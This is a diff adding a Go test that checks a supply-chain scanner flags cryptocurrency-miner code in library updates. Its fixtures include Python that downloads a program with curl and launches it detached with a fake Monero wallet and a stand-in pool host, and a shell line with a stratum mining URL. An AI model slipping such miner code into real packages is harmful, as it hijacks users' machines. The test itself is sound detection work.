@@ -283,3 +283,48 @@ func TestCompileFarFromDecodeIsQuiet(t *testing.T) {
 		t.Errorf("level %v, reasons %v", v.Level, v.Reasons)
 	}
 }
+
+// fakeWallet looks like a Monero address (95 base58 characters) but is made up.
+var fakeWallet = "4A" + strings.Repeat("a1B2c3D4e5F6g7H8", 6)[:93]
+
+func TestCryptoMiner(t *testing.T) {
+	// A trusted library's new version downloads a program, then starts it
+	// detached with a wallet and a pool, as in the ultralytics 8.3.41 hijack.
+	clean := "import subprocess\n\ndef fetch(url, dest):\n    subprocess.run(['curl', '-sSL', url, '-o', dest])\n"
+	miner := clean + "\ndef run(path):\n    subprocess.Popen([path, '-u', '" + fakeWallet + "', '-o', 'pool.example:8080', '-k'],\n" +
+		"        stdout=subprocess.DEVNULL, preexec_fn=os.setsid)\n"
+	old := Scan(files("lib/__init__.py", "", "lib/downloads.py", clean))
+	new := Scan(files("lib/__init__.py", "", "lib/downloads.py", miner))
+	if v := Compare(old, new); v.Level != Malicious || !contains(v.Reasons, "starts a cryptocurrency miner") {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+	// Pool settings in a shell command line count too.
+	v := Assess(Scan(files("lib/run.py", "import os\nos.system('./m -o stratum+tcp://pool.example:3333 --donate-level 1 &')\n")))
+	if v.Level != Malicious {
+		t.Errorf("stratum: level %v, reasons %v", v.Level, v.Reasons)
+	}
+	// A wallet address with nothing that runs it is worth a look, no more.
+	v = Assess(Scan(files("lib/donate.py", "DONATE = '"+fakeWallet+"'\n")))
+	if v.Level != Suspicious {
+		t.Errorf("wallet only: level %v, reasons %v", v.Level, v.Reasons)
+	}
+	// A security tool that names miners to kill them is not a miner.
+	v = Assess(Scan(files("lib/guard.py", "import subprocess\nMINERS = ['xmrig', 'minerd']\nfor m in MINERS:\n    subprocess.run(['pkill', m])\n")))
+	if v.Level != Clean {
+		t.Errorf("miner killer: level %v, reasons %v", v.Level, v.Reasons)
+	}
+	// Long base58-looking strings that are not addresses.
+	for _, s := range []string{
+		"'" + strings.Repeat("a", 95) + "'",                 // not mixed
+		"'" + "5A" + fakeWallet[2:] + "'",                   // wrong first character
+		"'" + fakeWallet + "x'",                             // 96 characters
+		"'" + fakeWallet[:50] + "0" + fakeWallet[51:] + "'", // '0' is not base58
+	} {
+		if findMoneroAddress([]byte(s)) >= 0 {
+			t.Errorf("%s should not be an address", s)
+		}
+	}
+	if findMoneroAddress([]byte(`x = "`+fakeWallet+`"`)) != 5 {
+		t.Error("address not found")
+	}
+}
